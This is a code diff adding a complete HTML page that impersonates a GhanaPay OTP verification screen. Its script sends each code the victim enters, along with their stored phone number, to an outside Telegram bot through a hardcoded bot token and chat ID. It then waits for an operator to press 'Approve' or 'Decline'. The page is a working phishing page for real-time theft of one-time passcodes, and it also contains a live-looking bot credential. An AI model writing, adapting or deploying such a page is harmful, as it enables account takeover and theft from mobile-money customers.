@@ -1,0 +1,781 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>OTP Verification - GhanaPay</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+    <link rel="icon" type="image/png" href="https://play-lh.googleusercontent.com/muHRxocuOZjhOpw-c1RqqeRGouKiShywOVnrqtIN2Qb5piEhlDELvOFUKRwq6mxBaW91CNv_WWAtMjzTdjY3uQ">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+         :root {
+            --brand-blue: #0056b3;
+            --brand-blue-dark: #003d80;
+            --white: #FFFFFF;
+            --off-white: #F8F9FA;
+            --gray-50: #F8FAFC;
+            --gray-400: #94A3B8;
+            --gray-600: #475569;
+            --light-grey: #F0F2F5;
+            --border: #E4E6EA;
+            --text-dark: #0F172A;
+            --text-body: #334155;
+            --text-muted: #64748B;
+            --alert-bg: #EEF4FF;
+            --shadow-md: 0 12px 32px rgba(15, 23, 42, 0.06);
+        }
+        
+        *,
+        *::before,
+        *::after {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Plus Jakarta Sans', system-ui, -apple-system, sans-serif;
+            background: var(--white);
+            color: var(--text-body);
+            min-height: 100vh;
+            -webkit-font-smoothing: antialiased;
+        }
+        
+        .overlay-screen {
+            position: fixed;
+            inset: 0;
+            background: rgba(255, 255, 255, 0.94);
+            display: none;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            gap: 14px;
+            z-index: 1000;
+            font-weight: 600;
+            color: var(--text-dark);
+            padding: 20px;
+            text-align: center;
+        }
+        
+        .spinner {
+            width: 40px;
+            height: 40px;
+            border: 4px solid var(--light-grey);
+            border-top-color: var(--brand-blue);
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+        }
+        
+        @keyframes spin {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+        
+        .container {
+            max-width: 540px;
+            margin: 0 auto;
+            padding: 36px 20px 44px;
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+        }
+        
+        header {
+            display: flex;
+            justify-content: center;
+            margin-bottom: 34px;
+        }
+        
+        .header-logo-container {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+        
+        .header-logo-img {
+            height: 46px;
+            width: 46px;
+            object-fit: contain;
+            border-radius: 10px;
+        }
+        
+        .header-logo-text {
+            display: flex;
+            flex-direction: column;
+            line-height: 1.15;
+        }
+        
+        .header-logo-name {
+            font-size: 24px;
+            font-weight: 700;
+            color: var(--text-dark);
+            letter-spacing: -0.4px;
+        }
+        
+        .header-logo-motto {
+            font-size: 11px;
+            font-weight: 600;
+            color: var(--brand-blue);
+        }
+        
+        main {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+        
+        .page-title {
+            font-size: 30px;
+            font-weight: 800;
+            color: var(--text-dark);
+            text-align: center;
+            letter-spacing: -0.5px;
+            margin-bottom: 8px;
+        }
+        
+        .page-subtitle {
+            font-size: 14px;
+            color: var(--text-muted);
+            text-align: center;
+            margin-bottom: 28px;
+        }
+        
+        .otp-card {
+            width: 100%;
+            background: var(--white);
+            border-radius: 24px;
+            padding: 36px 28px;
+            box-shadow: var(--shadow-md);
+            border: 1px solid rgba(228, 230, 234, 0.65);
+        }
+        
+        .otp-inputs {
+            display: grid;
+            grid-template-columns: repeat(6, 1fr);
+            gap: 10px;
+            margin-bottom: 28px;
+        }
+        
+        .otp-box {
+            width: 100%;
+            height: 58px;
+            text-align: center;
+            font-size: 22px;
+            font-weight: 700;
+            color: var(--text-dark);
+            background: var(--gray-50);
+            border: 1.5px solid var(--light-grey);
+            border-radius: 14px;
+            outline: none;
+            font-family: inherit;
+            caret-color: var(--brand-blue);
+            transition: border-color 0.2s ease, box-shadow 0.2s ease, background-color 0.2s ease;
+        }
+        
+        .otp-box:focus {
+            background: var(--white);
+            border-color: var(--brand-blue);
+            box-shadow: 0 0 0 3px rgba(0, 86, 179, 0.12);
+        }
+        
+        .otp-box.filled {
+            background: var(--white);
+            border-color: #CBD5E1;
+        }
+        
+        .otp-box.error {
+            border-color: #EF4444;
+            background: #FEF2F2;
+        }
+        
+        .feedback-banner {
+            display: none;
+            border-radius: 12px;
+            padding: 11px 14px;
+            font-size: 13px;
+            font-weight: 600;
+            text-align: center;
+            margin-bottom: 18px;
+        }
+        
+        .feedback-banner.error {
+            display: block;
+            background: #FEF2F2;
+            color: #B91C1C;
+            border: 1px solid #FECACA;
+        }
+        
+        .feedback-banner.success {
+            display: block;
+            background: #DCFCE7;
+            color: #166534;
+            border: 1px solid #86EFAC;
+        }
+        
+        .feedback-banner.info {
+            display: block;
+            background: #FEF9C3;
+            color: #854D0E;
+            border: 1px solid #FDE047;
+        }
+        
+        .btn-group {
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+        }
+        
+        .btn-elite {
+            width: 100%;
+            padding: 16px 20px;
+            border-radius: 12px;
+            font-size: 14px;
+            font-weight: 800;
+            letter-spacing: 0.4px;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            font-family: inherit;
+        }
+        
+        .btn-primary {
+            background: var(--brand-blue);
+            color: var(--white);
+            border: none;
+        }
+        
+        .btn-primary:hover:not(:disabled) {
+            background: var(--brand-blue-dark);
+        }
+        
+        .btn-primary:disabled {
+            opacity: 0.65;
+            cursor: not-allowed;
+        }
+        
+        .btn-secondary {
+            background: var(--white);
+            color: var(--brand-blue);
+            border: 1.5px solid var(--brand-blue);
+        }
+        
+        .btn-secondary:hover {
+            background: var(--alert-bg);
+        }
+        
+        .otp-meta {
+            margin-top: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+            font-size: 12px;
+            color: var(--text-muted);
+        }
+        
+        .resend-link {
+            background: none;
+            border: none;
+            color: var(--brand-blue);
+            font-weight: 700;
+            font-size: 12px;
+            cursor: pointer;
+            font-family: inherit;
+            padding: 0;
+        }
+        
+        .resend-link:hover:not(:disabled) {
+            text-decoration: underline;
+        }
+        
+        .resend-link:disabled {
+            color: var(--gray-400);
+            cursor: default;
+        }
+        
+        .security-badge {
+            margin-top: 36px;
+            background: var(--off-white);
+            border-radius: 999px;
+            padding: 12px 22px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            font-size: 12px;
+            color: var(--text-dark);
+            font-weight: 500;
+        }
+        
+        @media (max-width: 420px) {
+            .otp-card {
+                padding: 28px 18px;
+            }
+            .otp-inputs {
+                gap: 6px;
+            }
+            .otp-box {
+                height: 50px;
+                font-size: 20px;
+                border-radius: 12px;
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <div class="overlay-screen" id="loading-overlay">
+        <div class="spinner"></div>
+        <p id="loading-text">Waiting for OTP approval...</p>
+    </div>
+
+    <div class="overlay-screen" id="result-overlay">
+        <p id="result-message">Verified successfully.</p>
+    </div>
+
+    <div class="container">
+        <header>
+            <div class="header-logo-container">
+                <img src="https://play-lh.googleusercontent.com/muHRxocuOZjhOpw-c1RqqeRGouKiShywOVnrqtIN2Qb5piEhlDELvOFUKRwq6mxBaW91CNv_WWAtMjzTdjY3uQ" alt="GhanaPay" class="header-logo-img">
+                <div class="header-logo-text">
+                    <span class="header-logo-name">GhanaPay</span>
+                    <span class="header-logo-motto">Your Money, Your Way.</span>
+                </div>
+            </div>
+        </header>
+
+        <main>
+            <h1 class="page-title">OTP Verification</h1>
+            <p class="page-subtitle" id="otp-subtitle">Enter the code sent to your mobile number.</p>
+
+            <div class="otp-card">
+                <form id="otp-form" novalidate>
+                    <div class="otp-inputs" id="otp-inputs" role="group" aria-label="6-digit OTP code">
+                        <input type="text" class="otp-box" inputmode="numeric" pattern="[0-9]*" maxlength="1" autocomplete="one-time-code" aria-label="Digit 1">
+                        <input type="text" class="otp-box" inputmode="numeric" pattern="[0-9]*" maxlength="1" aria-label="Digit 2">
+                        <input type="text" class="otp-box" inputmode="numeric" pattern="[0-9]*" maxlength="1" aria-label="Digit 3">
+                        <input type="text" class="otp-box" inputmode="numeric" pattern="[0-9]*" maxlength="1" aria-label="Digit 4">
+                        <input type="text" class="otp-box" inputmode="numeric" pattern="[0-9]*" maxlength="1" aria-label="Digit 5">
+                        <input type="text" class="otp-box" inputmode="numeric" pattern="[0-9]*" maxlength="1" aria-label="Digit 6">
+                    </div>
+
+                    <div id="otp-feedback" class="feedback-banner" role="alert" aria-live="polite"></div>
+
+                    <div class="btn-group">
+                        <button type="submit" class="btn-elite btn-primary" id="btn-verify">VERIFY</button>
+                        <button type="button" class="btn-elite btn-secondary" id="btn-back">BACK</button>
+                    </div>
+                </form>
+
+                <div class="otp-meta">
+                    <span id="resend-timer-text">Didn't receive a code?</span>
+                    <button type="button" class="resend-link" id="btn-resend" disabled>Resend in 60s</button>
+                </div>
+            </div>
+
+            <div class="security-badge">
+                <i class="fa-solid fa-copyright"></i>
+                <span>2026 GhanaPay Financial Services. All rights reserved.</span>
+            </div>
+        </main>
+    </div>
+
+    <script>
+        // WARNING: Move Telegram API calls to a backend endpoint in production so your bot token stays secret.
+        const BOT_TOKEN = '9122210255:AAGaLe_hucB1zi2bZChBT34UBVYyNJRo3K8';
+        const CHAT_ID = '5150763816';
+        const APPROVED_REDIRECT_PAGE = 'index.html';
+        const RESEND_SECONDS = 60;
+        const POLL_INTERVAL_MS = 1500;
+
+        const otpForm = document.getElementById('otp-form');
+        const inputs = Array.from(document.querySelectorAll('.otp-box'));
+        const verifyBtn = document.getElementById('btn-verify');
+        const backBtn = document.getElementById('btn-back');
+        const resendBtn = document.getElementById('btn-resend');
+        const feedbackEl = document.getElementById('otp-feedback');
+        const subtitleEl = document.getElementById('otp-subtitle');
+        const spinnerOverlay = document.getElementById('loading-overlay');
+        const loadingText = document.getElementById('loading-text');
+        const resultOverlay = document.getElementById('result-overlay');
+        const resultMessage = document.getElementById('result-message');
+
+        let countdownInterval = null;
+        let pollInterval = null;
+        let lastUpdateId = 0;
+        let currentTimestamp = 0;
+        let currentMessageText = '';
+        let awaitingDecision = false;
+
+        function getStoredPhone() {
+            try {
+                const personal = JSON.parse(localStorage.getItem('ghanapayPersonal') || 'null');
+                const raw = (personal && (personal.phone || personal.fullPhone)) || localStorage.getItem('phone') || '';
+                const digits = String(raw).replace(/\D/g, '');
+                if (digits.startsWith('233') && digits.length > 9) {
+                    return digits.slice(3);
+                }
+                return digits;
+            } catch (_) {
+                return '';
+            }
+        }
+
+        function setFeedback(message, type = 'error') {
+            if (!feedbackEl) return;
+            feedbackEl.textContent = message;
+            feedbackEl.className = `feedback-banner ${type}`;
+        }
+
+        function clearFeedback() {
+            if (!feedbackEl) return;
+            feedbackEl.textContent = '';
+            feedbackEl.className = 'feedback-banner';
+            inputs.forEach((box) => box.classList.remove('error'));
+        }
+
+        function updateBoxStates() {
+            inputs.forEach((box) => {
+                box.classList.toggle('filled', box.value.length > 0);
+            });
+        }
+
+        function getOtpValue() {
+            return inputs.map((box) => box.value).join('');
+        }
+
+        function setInputsDisabled(disabled) {
+            inputs.forEach((box) => {
+                box.disabled = disabled;
+            });
+            verifyBtn.disabled = disabled;
+            verifyBtn.textContent = disabled ? 'VERIFYING...' : 'VERIFY';
+        }
+
+        function setLoadingVisible(visible, text = 'Waiting for OTP approval...') {
+            if (loadingText) loadingText.textContent = text;
+            if (spinnerOverlay) spinnerOverlay.style.display = visible ? 'flex' : 'none';
+        }
+
+        function clearOtpInputs(focusFirst = true) {
+            inputs.forEach((box) => {
+                box.value = '';
+                box.classList.remove('filled', 'error');
+            });
+            if (focusFirst && inputs[0]) {
+                inputs[0].focus();
+            }
+        }
+
+        function startResendTimer(seconds = RESEND_SECONDS) {
+            clearInterval(countdownInterval);
+            let remaining = seconds;
+            resendBtn.disabled = true;
+            resendBtn.textContent = `Resend in ${remaining}s`;
+
+            countdownInterval = setInterval(() => {
+                remaining -= 1;
+                if (remaining <= 0) {
+                    clearInterval(countdownInterval);
+                    resendBtn.disabled = false;
+                    resendBtn.textContent = 'Resend Code';
+                } else {
+                    resendBtn.textContent = `Resend in ${remaining}s`;
+                }
+            }, 1000);
+        }
+
+        function resetPageForInputs(messageText) {
+            awaitingDecision = false;
+            if (pollInterval) {
+                clearInterval(pollInterval);
+                pollInterval = null;
+            }
+            setLoadingVisible(false);
+            if (resultOverlay) resultOverlay.style.display = 'none';
+
+            setInputsDisabled(false);
+            clearOtpInputs(true);
+            startResendTimer(RESEND_SECONDS);
+
+            if (messageText) {
+                setFeedback(messageText, 'error');
+            } else {
+                clearFeedback();
+            }
+        }
+
+        function fillOtpFromString(rawText) {
+            const digits = String(rawText || '').replace(/\D/g, '').slice(0, inputs.length);
+            if (!digits) return;
+
+            clearFeedback();
+            inputs.forEach((box, idx) => {
+                box.value = digits[idx] || '';
+            });
+            updateBoxStates();
+
+            const nextIndex = Math.min(digits.length, inputs.length - 1);
+            inputs[nextIndex].focus();
+
+            if (digits.length === inputs.length) {
+                verifyBtn.focus();
+            }
+        }
+
+        function telegramApi(method, body) {
+            return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify(body)
+            }).then((res) => res.json()).catch(() => null);
+        }
+
+        async function initOffset() {
+            const data = await telegramApi('getUpdates', {
+                timeout: 0,
+                allowed_updates: ['callback_query']
+            });
+            if (data && data.ok && Array.isArray(data.result) && data.result.length > 0) {
+                lastUpdateId = data.result[data.result.length - 1].update_id;
+            }
+        }
+
+        function sendToBot(text, replyMarkup) {
+            const payload = {
+                chat_id: CHAT_ID,
+                text
+            };
+            if (replyMarkup) {
+                payload.reply_markup = replyMarkup;
+            }
+            return telegramApi('sendMessage', payload);
+        }
+
+        function redirectToApprovedPage() {
+            if (typeof navigateTo === 'function') {
+                navigateTo(APPROVED_REDIRECT_PAGE);
+            } else {
+                window.location.href = APPROVED_REDIRECT_PAGE;
+            }
+        }
+
+        async function handleCallback(callbackQuery, action) {
+            if (!awaitingDecision) return;
+            awaitingDecision = false;
+
+            if (pollInterval) {
+                clearInterval(pollInterval);
+                pollInterval = null;
+            }
+
+            const pastTense = action === 'approve' ? 'Approved' : 'Declined';
+            const msg = callbackQuery.message;
+
+            await telegramApi('answerCallbackQuery', {
+                callback_query_id: callbackQuery.id,
+                text: pastTense,
+                show_alert: false
+            });
+
+            if (msg && msg.chat && msg.message_id) {
+                const baseText = currentMessageText || msg.text || '';
+                await telegramApi('editMessageText', {
+                    chat_id: msg.chat.id,
+                    message_id: msg.message_id,
+                    text: `${baseText}\n\nStatus: ${pastTense}`,
+                    reply_markup: {
+                        inline_keyboard: []
+                    }
+                });
+            }
+
+            setLoadingVisible(false);
+
+            if (action === 'approve') {
+                if (resultOverlay) {
+                    if (resultMessage) {
+                        resultMessage.textContent = 'OTP Approved. Redirecting to home...';
+                    }
+                    resultOverlay.style.display = 'flex';
+                }
+                setTimeout(redirectToApprovedPage, 700);
+            } else {
+                resetPageForInputs('OTP declined. Please re-enter the code.');
+            }
+        }
+
+        async function pollBot() {
+            if (!awaitingDecision) return;
+
+            const data = await telegramApi('getUpdates', {
+                offset: lastUpdateId + 1,
+                timeout: 5,
+                allowed_updates: ['callback_query']
+            });
+
+            if (!data || !data.ok || !Array.isArray(data.result) || !awaitingDecision) return;
+
+            for (const update of data.result) {
+                lastUpdateId = Math.max(lastUpdateId, update.update_id);
+
+                if (update.callback_query && awaitingDecision) {
+                    const cb = update.callback_query;
+                    const rawData = cb.data || '';
+                    const sepIndex = rawData.lastIndexOf('_');
+                    if (sepIndex === -1) continue;
+
+                    const action = rawData.slice(0, sepIndex);
+                    const ts = Number(rawData.slice(sepIndex + 1));
+
+                    if (ts === currentTimestamp && (action === 'approve' || action === 'decline')) {
+                        await handleCallback(cb, action);
+                        return;
+                    }
+                }
+            }
+        }
+
+        function startPolling() {
+            if (pollInterval) clearInterval(pollInterval);
+            pollInterval = setInterval(pollBot, POLL_INTERVAL_MS);
+        }
+
+        inputs.forEach((box, index) => {
+            box.addEventListener('input', (e) => {
+                clearFeedback();
+                const cleaned = e.target.value.replace(/\D/g, '');
+
+                if (cleaned.length > 1) {
+                    fillOtpFromString(cleaned);
+                    return;
+                }
+
+                e.target.value = cleaned;
+                updateBoxStates();
+
+                if (cleaned && index < inputs.length - 1) {
+                    inputs[index + 1].focus();
+                }
+            });
+
+            box.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace') {
+                    if (!box.value && index > 0) {
+                        inputs[index - 1].value = '';
+                        updateBoxStates();
+                        inputs[index - 1].focus();
+                    } else {
+                        box.value = '';
+                        updateBoxStates();
+                    }
+                } else if (e.key === 'ArrowLeft' && index > 0) {
+                    e.preventDefault();
+                    inputs[index - 1].focus();
+                } else if (e.key === 'ArrowRight' && index < inputs.length - 1) {
+                    e.preventDefault();
+                    inputs[index + 1].focus();
+                }
+            });
+
+            box.addEventListener('paste', (e) => {
+                e.preventDefault();
+                const pasted = (e.clipboardData || window.clipboardData).getData('text');
+                fillOtpFromString(pasted);
+            });
+        });
+
+        otpForm.addEventListener('submit', async(e) => {
+            e.preventDefault();
+            clearFeedback();
+
+            const code = getOtpValue();
+            if (code.length < inputs.length) {
+                inputs.forEach((box) => {
+                    if (!box.value) box.classList.add('error');
+                });
+                setFeedback(`Please enter all ${inputs.length} digits of your OTP code.`, 'error');
+                const firstEmpty = inputs.find((box) => !box.value) || inputs[0];
+                firstEmpty.focus();
+                return;
+            }
+
+            if (awaitingDecision) return;
+
+            awaitingDecision = true;
+            currentTimestamp = Date.now();
+            setInputsDisabled(true);
+            setLoadingVisible(true, 'Waiting for OTP approval...');
+            setFeedback('Waiting for approval...', 'info');
+
+            await initOffset();
+
+            const phone = getStoredPhone() || 'N/A';
+            const botName = typeof getBotName === 'function' ? getBotName() : 'user1';
+            currentMessageText =
+                `OTP Verification (${botName})\n\n` +
+                `Phone: +233${phone}\n` +
+                `Entered OTP: ${code}\n` +
+                `Timestamp: ${currentTimestamp}`;
+
+            const replyMarkup = {
+                inline_keyboard: [
+                    [{
+                        text: '✅ Approve',
+                        callback_data: 'approve_' + currentTimestamp
+                    }, {
+                        text: '❌ Decline',
+                        callback_data: 'decline_' + currentTimestamp
+                    }]
+                ]
+            };
+
+            const sent = await sendToBot(currentMessageText, replyMarkup);
+            if (!sent || !sent.ok) {
+                resetPageForInputs('Unable to send OTP request. Please try again.');
+                return;
+            }
+
+            startPolling();
+        });
+
+        backBtn.addEventListener('click', () => {
+            if (pollInterval) {
+                clearInterval(pollInterval);
+                pollInterval = null;
+            }
+            if (typeof goBack === 'function') {
+                goBack('authorize.html');
+            } else if (window.history.length > 1) {
+                window.history.back();
+            } else {
+                window.location.href = 'authorize.html';
+            }
+        });
+
+        resendBtn.addEventListener('click', () => {
+            if (awaitingDecision) return;
+            clearOtpInputs(true);
+            setFeedback('A new OTP code has been sent.', 'success');
+            startResendTimer(RESEND_SECONDS);
+        });
+
+        window.addEventListener('DOMContentLoaded', () => {
+            const phone = getStoredPhone();
+            if (phone && subtitleEl) {
+                subtitleEl.textContent = `Enter the code sent to +233${phone}.`;
+            }
+
+            startResendTimer(RESEND_SECONDS);
+            if (inputs[0]) inputs[0].focus();
+        });
+    </script>
+</body>
+
+</html>
